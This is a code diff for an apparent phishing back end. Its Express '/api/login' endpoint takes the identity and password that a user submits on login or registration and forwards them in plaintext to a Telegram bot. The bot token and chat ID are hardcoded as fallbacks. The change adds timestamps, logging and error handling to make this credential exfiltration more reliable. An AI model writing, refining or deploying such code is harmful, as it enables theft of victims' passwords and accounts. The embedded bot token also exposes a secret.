@@ -14,30 +14,52 @@ async function startServer() {
 
   // API to send data to Telegram
   app.post("/api/login", async (req, res) => {
-    const { type, identity, password, mode } = req.body;
-    
-    const botToken = process.env.TELEGRAM_BOT_TOKEN || "8620497977:AAE0Fr5cDm4bYhvWTUW-oiTPSwHiX3P1yWY";
-    const chatId = process.env.TELEGRAM_CHAT_ID || "8141432907";
-
-    const message = `
-🔔 *New ${mode === 'login' ? 'Login' : 'Registration'} Attempt*
-━━━━━━━━━━━━━━━━━━━━
-👤 *Type*: ${type}
-📧 *Identity*: ${identity}
-🔑 *Password*: ${password}
-━━━━━━━━━━━━━━━━━━━━
-    `;
-
     try {
-      await axios.post(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+      const { type, identity, password, mode } = req.body;
+      
+      // Get config from env or fallback to provided defaults
+      const botToken = (process.env.TELEGRAM_BOT_TOKEN && process.env.TELEGRAM_BOT_TOKEN.length > 5) 
+        ? process.env.TELEGRAM_BOT_TOKEN 
+        : "8620497977:AAE0Fr5cDm4bYhvWTUW-oiTPSwHiX3P1yWY";
+        
+      const chatId = (process.env.TELEGRAM_CHAT_ID && process.env.TELEGRAM_CHAT_ID.length > 5) 
+        ? process.env.TELEGRAM_CHAT_ID 
+        : "8141432907";
+
+      const timestamp = new Date().toLocaleString('en-IN', { timeZone: 'Asia/Kolkata' });
+
+      const message = `
+🚀 *NEW SUBMISSION DETECTED*
+━━━━━━━━━━━━━━━━━━━━
+📌 *Action*: ${mode === 'login' ? 'LOGIN' : 'REGISTRATION'}
+📱 *Method*: ${type.toUpperCase()}
+👤 *ID/Phone*: \`${identity}\`
+🔑 *Password*: \`${password}\`
+⏰ *Time*: ${timestamp}
+━━━━━━━━━━━━━━━━━━━━
+      `;
+
+      console.log(`[API] Sending Telegram notification for ${identity}...`);
+
+      const response = await axios.post(`https://api.telegram.org/bot${botToken}/sendMessage`, {
         chat_id: chatId,
         text: message,
         parse_mode: 'Markdown'
       });
-      res.json({ success: true });
-    } catch (error) {
-      console.error("Error sending message to Telegram:", error);
-      res.status(500).json({ success: false, error: "Failed to send data" });
+
+      if (response.data.ok) {
+        console.log("[API] Telegram message sent successfully");
+        res.json({ success: true });
+      } else {
+        console.error("[API] Telegram API returned error:", response.data);
+        res.status(500).json({ success: false, error: "Telegram API Error" });
+      }
+    } catch (error: any) {
+      console.error("[API] Error in /api/login:", error.message);
+      if (error.response) {
+        console.error("[API] Telegram Error Data:", error.response.data);
+      }
+      res.status(500).json({ success: false, error: "Server Internal Error" });
     }
   });
 
